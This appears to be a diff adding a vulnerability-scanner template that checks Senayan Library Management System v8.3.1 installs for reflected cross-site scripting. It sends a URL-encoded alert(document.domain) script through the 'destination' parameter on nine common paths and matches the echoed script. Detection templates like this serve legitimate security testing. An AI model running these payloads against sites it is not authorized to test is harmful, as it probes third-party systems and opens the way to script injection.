@@ -1,0 +1,37 @@
+id: slims-8-akasia-xss
+info:
+  name: Senayan Library Management System v8.3.1 (Akasia) - Cross-Site Scripting
+  severity: medium
+  tags:
+  - senayan
+  - xss
+  - slims
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/index.php?destination=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E&p=member'
+  - '{{BaseURL}}/perpustakaan/index.php?destination=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E&p=member'
+  - '{{BaseURL}}/slims/index.php?destination=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E&p=member'
+  - '{{BaseURL}}/perpustakaan/slims/index.php?destination=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E&p=member'
+  - '{{BaseURL}}/e-library/index.php?destination=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E&p=member'
+  - '{{BaseURL}}/perpus/index.php?destination=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E&p=member'
+  - '{{BaseURL}}/digilib/index.php?destination=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E&p=member'
+  - '{{BaseURL}}/akasia/index.php?destination=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E&p=member'
+  - '{{BaseURL}}/library/index.php?destination=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E&p=member'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <script>alert(document.domain)</script>
+    - SLiMS
+  - type: word
+    part: all
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
